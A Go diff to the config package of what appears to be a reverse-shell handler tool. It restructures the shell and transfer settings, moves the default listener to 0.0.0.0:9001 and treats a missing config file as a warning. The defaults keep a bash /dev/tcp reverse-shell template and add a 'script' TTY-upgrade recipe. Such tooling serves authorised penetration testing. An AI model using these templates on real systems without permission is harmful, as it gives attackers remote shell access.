@@ -1,6 +1,7 @@
 package config
 
 import (
+	"errors"
 	"fmt"
 	"os"
 	"path/filepath"
@@ -31,14 +32,12 @@ type InterfaceConfig struct {
 }
 
 type ShellConfig struct {
-	Method  string `toml:"method"`
-	Term    string `toml:"term"`
-	Command string `toml:"command"`
+	Recipe []string `toml:"recipe"`
 }
 
 type TransferConfig struct {
-	Timeout   int `toml:"timeout"`
-	PortStart int `toml:"port_start"`
+	Timeout   int    `toml:"timeout"`
+	PortStart string `toml:"port_start"`
 }
 
 type ReverConfig struct {
@@ -50,24 +49,23 @@ func DefaultConfig() *Config {
 	return &Config{
 		Listener: ListenerConfig{
 			Host: "0.0.0.0",
-			Port: "4242",
+			Port: "9001",
 		},
 		Interface: InterfaceConfig{
 			Name: "eth0",
 		},
 		Shell: ShellConfig{
-			Method:  "auto",
-			Term:    "xterm-256color",
-			Command: "/bin/bash",
+			Recipe: []string{"script -qc /bin/bash /dev/null"},
 		},
 		Transfer: TransferConfig{
 			Timeout:   30,
-			PortStart: 0,
+			PortStart: "0",
 		},
 		Rever: ReverConfig{
-			Selected: 1,
+			Selected: 0,
 			Revers:   []string{"bash -i >& /dev/tcp/%s/%s 0>&1"},
 		},
+		Log: log.NewLogger(log.INFO),
 	}
 }
 
@@ -88,10 +86,11 @@ func Load(path string) (*Config, error) {
 	}
 
 	if _, err := toml.DecodeFile(path, cfg); err != nil {
-		return cfg, fmt.Errorf("error loading config: %w", err)
+		if !errors.Is(err, os.ErrNotExist) {
+			return cfg, fmt.Errorf("error loading config: %w", err)
+		}
+		cfg.Log.Warning("No config file was loaded, using default config")
 	}
-
-	cfg.Log = log.NewLogger(log.INFO)
 
 	return cfg, nil
 }
